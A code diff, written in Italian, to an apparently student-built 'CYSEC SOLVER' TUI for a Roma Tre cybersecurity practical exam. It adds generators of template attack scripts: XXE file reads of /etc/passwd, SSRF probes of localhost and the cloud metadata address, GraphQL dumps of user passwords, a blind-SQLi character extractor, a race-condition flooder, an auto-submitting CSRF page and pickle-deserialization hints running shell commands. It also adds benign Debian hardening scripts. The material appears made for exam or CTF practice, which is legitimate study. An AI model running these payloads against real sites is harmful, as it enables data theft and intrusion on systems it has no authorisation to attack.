@@ -1514,6 +1514,21 @@ def ask(p):
     return input(p).strip()
 
 
+def _box(title, sub=""):
+    """Intestazione pulita e uniforme per le schermate del TUI (ASCII-safe)."""
+    print("\n" + "=" * 56)
+    print("  " + title)
+    if sub:
+        print("  " + sub)
+    print("=" * 56)
+
+
+def _hint(*msgs):
+    """Righe-suggerimento guidate, visibili in qualsiasi terminale (ASCII)."""
+    for m in msgs:
+        print("   suggerimento: " + m)
+
+
 def inject_points(url):
     """URL con 'FUZZ' nel punto di iniezione.
     - se c'e' gia' FUZZ -> [url]
@@ -2938,21 +2953,31 @@ def _es_edit_menu(fn):
         elif c == "e":
             edit_script(fn)                       # apre $EDITOR/nano; salva ed esci per tornare
         elif c == "x":
+            if "<<<" in open(fn).read():
+                print("  [!] ci sono ancora <<<placeholder>>> da sostituire: edita (e) prima di eseguire.")
+                continue
+            ext = os.path.splitext(fn)[1]
+            interp = {".py": ["python3"], ".sh": ["bash"]}.get(ext)
+            if not interp:
+                print(f"  (questo file ({ext or 'senza estensione'}) non si esegue: aprilo col browser/a mano)")
+                continue
             print(f"\n--- eseguo ./{fn} (sul sistema) ---")
-            rc = subprocess.call(["bash", fn])    # lo script stampa [OK]/[KO] da se'
+            rc = subprocess.call(interp + [fn])   # lo script stampa [OK]/[KO] da se'
             print(f"--- fine (exit {rc}) ---")
         elif c == "n":
-            new = ask(" nuovo nome file (.sh) > ").strip()
+            new = ask(" nuovo nome file > ").strip()
             if not new:
                 continue
-            if not new.endswith(".sh"):
-                new += ".sh"
+            stem, ext = os.path.splitext(fn)
+            if not os.path.splitext(new)[1]:
+                new += ext or ".sh"
             shutil.copy(fn, new)
-            os.chmod(new, 0o755)
-            d = fn[:-3] + "_descrizione.txt"      # porta con se' anche la descrizione
+            if os.path.splitext(new)[1] in (".sh", ".py"):
+                os.chmod(new, 0o755)
+            d = stem + "_descrizione.txt"          # porta con se' anche la descrizione, se c'e'
             if os.path.exists(d):
-                shutil.copy(d, new[:-3] + "_descrizione.txt")
-            print(f" salvato -> ./{new} (+ descrizione)")
+                shutil.copy(d, os.path.splitext(new)[0] + "_descrizione.txt")
+            print(f" salvato -> ./{new}")
         else:
             print(" scelta non valida")
 
@@ -3041,12 +3066,14 @@ def t_harden(topic=None):
     WIN.clear()
     HIT.clear()
     while True:
-        print("\n=== HARDENING del sistema (Debian) ===")
+        _box("HARDENING del sistema (Debian)")
         for i, k in enumerate(keys, 1):
             print(f"  {i:>2}. {k}")
         print("   a. TUTTI gli argomenti")
         print("   g. GENERA lo script bash di consegna per un esercizio del prof")
         print("   d. AUDIT read-only del sistema (SUID, sudo, porte, docker...)")
+        _hint("flusso tipico: d (vedi lo stato) -> g (genera lo script) -> adatta -> esegui.",
+              "l'esercizio non e' tra questi 18? torna al menu e scegli 3 (SCENARI) per lo scheletro.")
         c = ask("\n numero=mostra i comandi  |  a=tutti  |  g=genera script  |  d=audit  |  "
                 "t=comandi finora  |  s=salva solve.sh  |  e=edita  |  0=indietro > ")
         if c in ("0", ""):
@@ -3076,6 +3103,277 @@ def t_harden(topic=None):
             print(" scelta non valida")
 
 
+# ===========================================================================
+# SCENARI NON COPERTI dall'automazione: generano uno SCRIPT-BASE guidato
+# (con <<<placeholder>>> da sostituire e commenti '# >>>' che spiegano i passi).
+# Servono quando la tecnica non e' tra gli attacchi automatici: parti da qui,
+# adatti i placeholder e lanci/consegni. kind: web | hard ; ext: sh | py | html.
+# ===========================================================================
+SCENARI = [
+ ("generico_web", "Richiesta web su misura (replay/tamper)", "web", "sh", r"""#!/usr/bin/env bash
+set -euo pipefail
+# Richiesta web su misura: adatta e lancia. Scegli UN caso, scommenta, adatta.
+U="<<<http://IP:PORTA/endpoint>>>"
+COOKIE="<<<name=value>>>"            # >>> cookie di sessione se serve, altrimenti lascia ""
+curl -s "$U?param=valore" -b "$COOKIE" | grep -oE 'flag\{[^}]+\}' || true
+# POST form:   curl -s "$U" -b "$COOKIE" --data-urlencode "campo=valore"
+# POST JSON:   curl -s "$U" -b "$COOKIE" -H 'Content-Type: application/json' --data '{"k":"v"}'
+# altro metodo/header: curl -s -X PUT "$U" -H 'X-Forwarded-For: 127.0.0.1' --data 'x=1'
+# >>> se e' dietro login: autentica prima e riusa lo stesso cookie.
+"""),
+
+ ("xxe", "XXE: leggi un file via entity XML esterna", "web", "sh", r"""#!/usr/bin/env bash
+set -euo pipefail
+# XXE (XML External Entity): l'endpoint accetta XML -> leggi un file del server.
+U="<<<http://IP:PORTA/endpoint-xml>>>"
+FILE="<<</etc/passwd oppure /flag.txt>>>"
+curl -s "$U" -H 'Content-Type: application/xml' --data-binary @- <<XML | grep -oE 'flag\{[^}]+\}|root:.*' || true
+<?xml version="1.0"?>
+<!DOCTYPE r [ <!ENTITY x SYSTEM "file://$FILE"> ]>
+<r>&x;</r>
+XML
+# >>> per i sorgenti PHP usa: php://filter/convert.base64-encode/resource=index.php
+"""),
+
+ ("ssrf_oob", "SSRF out-of-band (il server fetcha un URL tuo)", "web", "sh", r"""#!/usr/bin/env bash
+set -euo pipefail
+# SSRF: un parametro fa scaricare al SERVER un URL che gli dai tu.
+U="<<<http://IP:PORTA/fetch?url=FUZZ>>>"          # >>> lascia FUZZ dove va l'URL
+LISTENER="<<<http://TUO_IP:8000/>>>"              # >>> avvia: python3 -m http.server 8000
+for t in "$LISTENER" "http://127.0.0.1/" "http://localhost/" "file:///etc/passwd" "http://169.254.169.254/latest/meta-data/"; do
+  echo "== $t =="; curl -s "${U/FUZZ/$t}" | head -20
+done
+# >>> guarda la risposta e i log del listener: servizi interni, metadati, o la flag.
+"""),
+
+ ("graphql", "GraphQL: introspection + dump campi", "web", "sh", r"""#!/usr/bin/env bash
+set -euo pipefail
+# GraphQL: prima scopri lo schema, poi interroga i campi utili.
+U="<<<http://IP:PORTA/graphql>>>"
+echo "== introspection =="
+curl -s "$U" -H 'Content-Type: application/json' --data '{"query":"{__schema{types{name fields{name}}}}"}' | head -40
+echo; echo "== query mirata (adatta ai nomi trovati sopra) =="
+curl -s "$U" -H 'Content-Type: application/json' --data '{"query":"{ users { username password } }"}'
+# >>> cerca tipi tipo User/Flag/Secret e rifai la query con i loro campi.
+"""),
+
+ ("blind_sqli", "SQLi blind (boolean/time) char-by-char", "web", "py", r"""#!/usr/bin/env python3
+# SQLi BLIND: estrae un dato un carattere alla volta. Adatta URL, parametro, ORACOLO.
+import urllib.request, urllib.parse, string
+URL   = "<<<http://IP:PORTA/page>>>"
+PARAM = "<<<id>>>"
+SUB   = "(SELECT GROUP_CONCAT(flag) FROM flags)"   # >>> adatta tabella/colonna
+CHARS = string.printable.strip()
+
+def truthy(payload):
+    q = urllib.parse.urlencode({PARAM: payload})
+    body = urllib.request.urlopen(URL + "?" + q, timeout=10).read().decode("utf-8", "replace")
+    return "<<<testo presente solo se la condizione e' VERA>>>" in body   # >>> l'ORACOLO
+
+out = ""
+for i in range(1, 60):
+    for c in CHARS:
+        if truthy("1' AND SUBSTRING(%s,%d,1)='%s'-- -" % (SUB, i, c)):
+            out += c; print(out); break
+    else:
+        break
+print("RISULTATO:", out)
+# >>> variante TIME-BASED: metti SLEEP(2) nella condizione e misura time.time().
+"""),
+
+ ("race", "Race condition: N richieste in parallelo", "web", "py", r"""#!/usr/bin/env python3
+# RACE CONDITION: stessa azione ripetuta in parallelo (es. riscatta 2 volte un voucher).
+import urllib.request, threading
+URL  = "<<<http://IP:PORTA/endpoint>>>"
+DATA = b"<<<campo=valore>>>"       # >>> b"" per una GET
+def hit():
+    try:
+        r = urllib.request.urlopen(URL, data=DATA or None, timeout=10)
+        print(r.status, r.read()[:80])
+    except Exception as e:
+        print("err", e)
+ts = [threading.Thread(target=hit) for _ in range(30)]
+for t in ts: t.start()
+for t in ts: t.join()
+# >>> verifica se un'azione a uso singolo e' passata piu' volte (saldo, voto, codice).
+"""),
+
+ ("csrf_poc", "CSRF: pagina PoC auto-submit", "web", "html", r"""<!-- CSRF PoC: apri questo file nel browser mentre sei LOGGATO nel sito bersaglio. -->
+<!-- Adatta action, method e i campi del form. -->
+<html><body onload="document.forms[0].submit()">
+  <form action="<<<http://IP:PORTA/endpoint>>>" method="POST">
+    <input type="hidden" name="<<<campo>>>" value="<<<valore>>>">
+  </form>
+</body></html>
+"""),
+
+ ("deserial", "Deserializzazione insicura (guida + placeholder)", "web", "sh", r"""#!/usr/bin/env bash
+set -euo pipefail
+# Deserializzazione insicura: il payload dipende dal linguaggio. Qui il placeholder.
+U="<<<http://IP:PORTA/endpoint>>>"
+DOVE="<<<cookie o parametro che riceve il blob>>>"
+PAYLOAD="<<<blob serializzato / base64>>>"
+# >>> PHP:    oggetto O:4:"User":... -> gadget chain (phpggc)
+# >>> Python: pickle con __reduce__ -> os.system('cat /flag*'); poi base64
+# >>> Java:   ysoserial (se ammesso)
+curl -s "$U" -b "$DOVE=$PAYLOAD"
+# >>> individua il tipo esatto dal sorgente/errore, poi costruisci la catena.
+"""),
+
+ ("generico_hard", "Hardening GENERICO: scheletro da compilare", "hard", "sh", r"""#!/usr/bin/env bash
+set -euo pipefail
+# Scheletro per QUALSIASI esercizio di hardening non previsto dai 18.
+# 1) PARAMETRI (adatta ai valori della consegna)
+VAR="<<<valore>>>"
+# 2) AZIONE (comandi che applicano la configurazione; sudo dove serve)
+<<<metti qui i comandi, es: echo "..." | sudo tee /etc/... ; sudo chmod 640 /etc/...>>>
+# 3) VERIFICA (vera solo se la configurazione e' DAVVERO applicata)
+echo "[VERIFICA]"
+if <<<condizione-di-verifica>>>; then echo "[OK]"; else echo "[KO]"; exit 1; fi
+"""),
+
+ ("ssh_hard", "SSH: no root login, solo chiavi (no password)", "hard", "sh", r"""#!/usr/bin/env bash
+set -euo pipefail
+# Hardening SSH: niente login di root, solo chiavi pubbliche (password off).
+CONF=/etc/ssh/sshd_config.d/99-harden.conf
+sudo tee "$CONF" >/dev/null <<EOF
+PermitRootLogin no
+PasswordAuthentication no
+PubkeyAuthentication yes
+EOF
+sudo sshd -t && { sudo systemctl reload ssh 2>/dev/null || sudo systemctl reload sshd; }
+echo "[VERIFICA]"
+sudo sshd -T | grep -iE 'permitrootlogin no|passwordauthentication no' && echo "[OK]" || { echo "[KO]"; exit 1; }
+# >>> ATTENZIONE: devi avere gia' una chiave caricata o ti chiudi fuori.
+"""),
+
+ ("fail2ban", "fail2ban: banna IP dopo troppi tentativi SSH", "hard", "sh", r"""#!/usr/bin/env bash
+set -euo pipefail
+sudo apt-get update -qq && sudo apt-get install -y fail2ban >/dev/null
+sudo tee /etc/fail2ban/jail.d/ssh.local >/dev/null <<EOF
+[sshd]
+enabled = true
+maxretry = 3
+bantime = 600
+EOF
+sudo systemctl enable --now fail2ban
+echo "[VERIFICA]"
+sudo fail2ban-client status sshd >/dev/null 2>&1 && echo "[OK]" || { echo "[KO]"; exit 1; }
+"""),
+
+ ("sysctl", "Kernel hardening via sysctl", "hard", "sh", r"""#!/usr/bin/env bash
+set -euo pipefail
+# Hardening kernel: adatta le chiavi a cio' che chiede la consegna.
+CONF=/etc/sysctl.d/99-harden.conf
+sudo tee "$CONF" >/dev/null <<EOF
+net.ipv4.ip_forward = 0
+net.ipv4.conf.all.rp_filter = 1
+net.ipv4.conf.all.accept_redirects = 0
+kernel.randomize_va_space = 2
+EOF
+sudo sysctl --system >/dev/null
+echo "[VERIFICA]"
+sysctl net.ipv4.ip_forward | grep -q '= 0' && echo "[OK]" || { echo "[KO]"; exit 1; }
+"""),
+
+ ("cron", "Job pianificato (cron)", "hard", "sh", r"""#!/usr/bin/env bash
+set -euo pipefail
+USER_T="<<<root>>>"
+SCHED="<<<0 3 * * *>>>"              # >>> min ora giorno mese giorno-sett
+CMD="<<</usr/local/bin/script.sh>>>"
+echo "$SCHED $USER_T $CMD" | sudo tee /etc/cron.d/esame-task >/dev/null
+sudo chmod 644 /etc/cron.d/esame-task
+echo "[VERIFICA]"
+grep -qF "$CMD" /etc/cron.d/esame-task && echo "[OK]" || { echo "[KO]"; exit 1; }
+"""),
+
+ ("mount_noexec", "/tmp senza esecuzione (noexec,nosuid,nodev)", "hard", "sh", r"""#!/usr/bin/env bash
+set -euo pipefail
+sudo cp /etc/fstab /etc/fstab.bak
+grep -q ' /tmp ' /etc/fstab || echo 'tmpfs /tmp tmpfs defaults,noexec,nosuid,nodev 0 0' | sudo tee -a /etc/fstab >/dev/null
+sudo mount -o remount,noexec,nosuid,nodev /tmp 2>/dev/null || sudo mount /tmp
+echo "[VERIFICA]"
+mount | grep ' /tmp ' | grep -q noexec && echo "[OK]" || { echo "[KO]"; exit 1; }
+"""),
+
+ ("umask", "umask di default piu' restrittiva", "hard", "sh", r"""#!/usr/bin/env bash
+set -euo pipefail
+VAL="<<<077>>>"                      # >>> 077 = file privati; 027 = gruppo in lettura
+grep -q "umask $VAL" /etc/profile || echo "umask $VAL" | sudo tee -a /etc/profile >/dev/null
+echo "[VERIFICA]"
+grep -q "umask $VAL" /etc/profile && echo "[OK]" || { echo "[KO]"; exit 1; }
+"""),
+
+ ("auditd", "auditd: traccia gli accessi a un file", "hard", "sh", r"""#!/usr/bin/env bash
+set -euo pipefail
+TARGET="<<</etc/shadow>>>"
+sudo apt-get install -y auditd >/dev/null 2>&1 || true
+echo "-w $TARGET -p wa -k watch" | sudo tee -a /etc/audit/rules.d/esame.rules >/dev/null
+sudo auditctl -w "$TARGET" -p wa -k watch 2>/dev/null || true
+echo "[VERIFICA]"
+sudo auditctl -l 2>/dev/null | grep -qF "$TARGET" && echo "[OK]" || echo "[nota] regola scritta; attiva dopo restart di auditd"
+"""),
+]
+
+
+def _scenari_list(kind=None):
+    print("\n  Scenari (generano uno script-base da adattare, con <<<placeholder>>> + guida '# >>>'):")
+    last = None
+    for i, (key, title, k, ext, _) in enumerate(SCENARI, 1):
+        if k != last:
+            print(f"\n   [{'WEB avanzato' if k == 'web' else 'HARDENING extra'}]")
+            last = k
+        print(f"  {i:>2}. {title}   (scenario_{key}.{ext})")
+
+
+def gen_scenario(n, save=True):
+    """Scrive uno script-base per uno scenario non coperto dall'automazione."""
+    import os
+    key, title, kind, ext, body = SCENARI[n]
+    fn = f"scenario_{key}.{ext}"
+    if not body.endswith("\n"):
+        body += "\n"
+    if save:
+        with open(fn, "w") as f:
+            f.write(body)
+        if ext in ("sh", "py"):
+            os.chmod(fn, 0o755)
+        print(f"\n[salvato] ./{fn}  -> sostituisci i <<<placeholder>>>, segui i '# >>>', poi esegui/consegna\n")
+    print(body)
+    return fn
+
+
+def t_scenari(which=None):
+    """Scenari NON coperti dall'automazione: genera uno script-base guidato
+    (placeholder + commenti '# >>>') per tecniche web avanzate (XXE, SSRF/OOB,
+    GraphQL, blind SQLi, race, CSRF, deserializzazione) e hardening extra (SSH,
+    fail2ban, sysctl, cron, mount noexec, umask, auditd) + uno scheletro generico."""
+    if which is not None:                         # da CLI: ./solver scenari [n]
+        if which.isdigit() and 1 <= int(which) <= len(SCENARI):
+            gen_scenario(int(which) - 1)
+        else:
+            _scenari_list()
+            print("\n  uso: ./solver scenari <numero>")
+        return
+    if not sys.stdin.isatty():
+        _scenari_list()
+        return
+    while True:
+        _box("SCENARI non coperti", "script-base guidati da adattare e lanciare")
+        _hint("usa questo quando la tecnica NON e' tra gli attacchi automatici (menu 1).",
+              "ogni script ha <<<placeholder>>> da sostituire e righe '# >>>' che spiegano i passi.",
+              "dopo aver generato: v=vedi  e=edita (sostituisci i placeholder)  x=esegui  n=salva.")
+        _scenari_list()
+        s = ask("\n numero scenario  (0=indietro) > ")
+        if s in ("0", ""):
+            break
+        if s.isdigit() and 1 <= int(s) <= len(SCENARI):
+            fn = gen_scenario(int(s) - 1)
+            _es_edit_menu(fn)
+        else:
+            print(" scelta non valida")
+
+
 TOOLS = [
     ("auto", "Analisi automatica completa (URL -> tutto)", t_auto),
     ("sqli", "SQL Injection", t_sqli),
@@ -3097,6 +3395,7 @@ TOOLS = [
     ("scan", "Network Scan (TCP)", t_scan),
     ("harden", "Hardening sistema (sezione dedicata)", t_harden),
     ("audit", "Audit hardening read-only (SUID/sudo/porte/docker)", harden_audit),
+    ("scenari", "Scenari non coperti: genera script-base guidato (web+hardening)", t_scenari),
 ]
 CLI = {name: fn for name, _, fn in TOOLS}
 LABEL = {name: label for name, label, _ in TOOLS}
@@ -3121,6 +3420,8 @@ HINTS = {
     "race": "la stessa azione ripetuta in parallelo (race condition)",
     "decode": "stringa codificata (base64 annidato, hex, rot13, url)",
     "harden": "esercizi di hardening: comandi Debian + GENERA lo script bash di consegna (g)",
+    "audit": "fotografa la sicurezza del sistema (SUID, sudo, porte, docker...) senza toccare nulla",
+    "scenari": "tecnica non tra gli automatici? genera uno script-base guidato da adattare",
 }
 
 # menu raggruppato per categoria
@@ -3130,21 +3431,22 @@ GROUPS = [
     ("SSRF / XSS / CSRF", ["ssrf", "xss", "csrf"]),
     ("Sessioni e token", ["cookie", "jwt"]),
     ("Logica, richieste, brute", ["req", "redir", "brute", "race", "decode"]),
-    ("Hardening di sistema", ["harden"]),
+    ("Hardening di sistema", ["harden", "audit"]),
+    ("Scenari non coperti (script-base guidati)", ["scenari"]),
 ]
 
 
 def home():
     """TUI principale: scegli l'attacco a un sito web (con URL) o l'hardening."""
     while True:
-        print("\n" + "=" * 48)
-        print("                 CYSEC  SOLVER")
-        print("   prova pratica Cybersecurity P1 - Roma Tre")
-        print("=" * 48)
-        print("  1. Attacca un sito WEB         (inserisci l'URL)")
-        print("  2. HARDENING / sicurezza del sistema")
-        print("  3. Strumenti singoli (avanzato)")
+        _box("CYSEC  SOLVER", "prova pratica Cybersecurity P1 - Roma Tre")
+        print("  1. Attacca un sito WEB            (incolla l'URL, fa tutto da solo)")
+        print("  2. HARDENING / sicurezza sistema  (esercizi + genera script + audit)")
+        print("  3. SCENARI non coperti            (script-base guidati da adattare)")
+        print("  4. Strumenti singoli (avanzato)")
         print("  0. Esci")
+        _hint("non sai da dove partire? WEB -> 1 (prova tutto),  sistema -> 2.",
+              "una tecnica non esce dall'automatico? -> 3 per lo scheletro guidato.")
         c = ask("\n scegli > ")
         if c in ("0", ""):
             break
@@ -3154,6 +3456,8 @@ def home():
             elif c == "2":
                 t_harden()
             elif c == "3":
+                t_scenari()
+            elif c == "4":
                 menu()
             else:
                 print(" scelta non valida")
@@ -3164,7 +3468,9 @@ def home():
 def menu():
     order = [n for _, names in GROUPS for n in names]
     while True:
-        print("\n=== Strumenti singoli ===  (diretto: ./solver <tool> [url])")
+        _box("Strumenti singoli (avanzato)", "diretto: ./solver <tool> [url]")
+        _hint("ogni tool ha sotto una riga che dice QUANDO usarlo.",
+              "in dubbio: 'auto' prova tutto da solo sull'URL.")
         i = 0
         for cat, names in GROUPS:
             print(f"\n {cat}")
@@ -3194,6 +3500,8 @@ def usage():
     print("     ./solver <url>           analisi web automatica diretta")
     print("     ./solver harden          hardening di sistema")
     print("     ./solver es [n]          genera lo script di consegna dell'esercizio n (lista se senza n)")
+    print("     ./solver audit           audit read-only del sistema (SUID, sudo, porte, docker...)")
+    print("     ./solver scenari [n]     genera lo script-base guidato di uno scenario non coperto")
     print("     ./solver <tool> [url]    un tool singolo")
     for cat, names in GROUPS:
         print(f"\n {cat}")
@@ -3225,7 +3533,7 @@ if __name__ == "__main__":
                 usage()
                 sys.exit(2)
             fn(*sys.argv[2:])
-            if fn not in (t_auto, t_harden, harden_audit):   # questi gestiscono il TRACE da se'
+            if fn not in (t_auto, t_harden, harden_audit, t_scenari):   # questi gestiscono il TRACE da se'
                 dump_trace()
         else:
             home()
